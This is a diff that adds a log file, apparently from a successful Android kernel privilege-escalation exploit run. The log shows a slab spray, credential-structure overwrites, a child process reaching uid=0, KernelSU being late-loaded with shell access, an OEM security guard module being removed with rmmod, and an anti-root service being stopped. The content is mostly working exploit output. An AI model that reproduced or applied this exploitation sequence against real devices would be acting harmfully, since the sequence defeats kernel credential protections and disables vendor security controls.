@@ -1,0 +1,56 @@
+16:29:59  [+] plant1 target=16971 etid=16985 zombie code=2 status=9
+16:29:59  [dbg] plant1 mm_page_free pfn=0x98f164 order=1
+16:29:59  [dbg] plant1 spray round=1 at free (no churn)
+16:29:59  [+] plant1 free_seen=1 burst hit=1 after 7ms
+16:29:59  [+] plant1 reaped status=0x9
+16:29:59  [+] plant1 write mode=zero target=0xffffffdf7576a2d9
+16:29:59  [ksu] panic_on_warn=0
+16:29:59  [+] stage fake_uid target=0xffffff890473c8c0 mode=zero attempt=1
+16:30:00  [+] plant1 base=0xffffff7f80000000 slabs=67 pfns=63 recs=2048 kept=2048
+16:30:00  [slab] pre-exec active=4960 total=4960
+16:30:00  [+] plant1 V=0xffffff886a1df9c8 A=0xffffff886a1dfa40 pfn=0x8ea1df slab=0x8ea1de slide=0x1ef3400000 recs=2048 slab_own=31/32 base=0xffffff7f80000000
+16:30:00  [+] plant1 target=17003 etid=17010 zombie code=2 status=9
+16:30:00  [dbg] plant1 mm_page_free pfn=0x8ea1de order=1
+16:30:00  [dbg] plant1 spray round=1 at free (no churn)
+16:30:00  [+] plant1 free_seen=1 burst hit=1 after 2ms
+16:30:00  [+] plant1 reaped status=0x9
+16:30:00  [+] plant1 write mode=zero target=0xffffff890473c8c0
+16:30:00  [+] cred writes landed, waking child
+16:30:00  [child] woke uid=0 euid=0
+16:30:00  [fake] child uid=0 euid=0; one-shot late-load then park
+16:30:00  LATE_LOAD_CMD='<manager-apk-dir>/lib/arm64/libksud.so' late-load --kmi android15-6.6 --allow-shell --package-name me.weishu.kernelsu 2>&1; echo LATE_LOAD_RC=$?
+16:30:00  [+] child report stage=2 uid=0 euid=0 setuid(0)=0 errno=0 resuid=0/0/0 wake=1/0
+16:30:00  PLANT_CRED_OK child=16952
+16:30:00  PARKED=1
+16:30:00  [trace] buffer_size_kb restored to 1410
+16:30:00  [!] fake cred page held; child parked after late-load -- parking without reap (zombie held)
+16:30:00  LATE_LOAD_RC=0
+16:30:00  LATE_LOAD_SHELL_RC=0
+16:30:00  PLANT_OK: cred ready (enforce=Permissive, one-shot late-load running)
+16:30:00  [2/4] wait for kernelsu late-load (ran by fake-cred child)
+16:30:00  MODULE_STATE=Loading (init has not completed)
+16:30:00  MODULE_LOADED
+16:30:00  [3/4] wait for su
+16:30:00  [4/4] manager setup
+16:30:00  UNLOAD_GUARD: rmmod oplus_secure_guard_new
+16:30:00  UNLOAD_GUARD_RC=0
+16:30:00  UNLOAD_GUARD_GONE
+16:30:00  KSUD_INSTALL_RC=0
+16:30:00  ANTIROOT_STOP_RC=0
+16:30:00  stopped
+16:30:00  ANTIROOT_STATE=stopped
+16:30:00  SUSFS_SKIP
+16:30:01  package:com.oplus.exsystemservice
+16:30:01  Text file busy (os error 26)uid=0(root) gid=0(root) groups=0(root) context=u:r:ksu:s0
+16:30:01  Enforcing
+16:30:01  kernelsu 192512 1 - Live 0x0000000000000000 (O)
+16:30:01  SU_ID_RC=0
+16:30:01  Package com.oplus.exsystemservice new state: enabled
+16:30:01  SCREENSHOT_STACK_ENABLED=com.oplus.exsystemservice rc=0
+16:30:01  MANAGER_START=late-load
+16:30:01  package:com.oplus.screenshot
+16:30:01  SCREENSHOT_STACK_OK=com.oplus.screenshot
+16:30:01  DONE
+16:30:01  exploit exit=0
+16:30:01  KernelSU module loaded
+16:30:01  Restored ftrace state
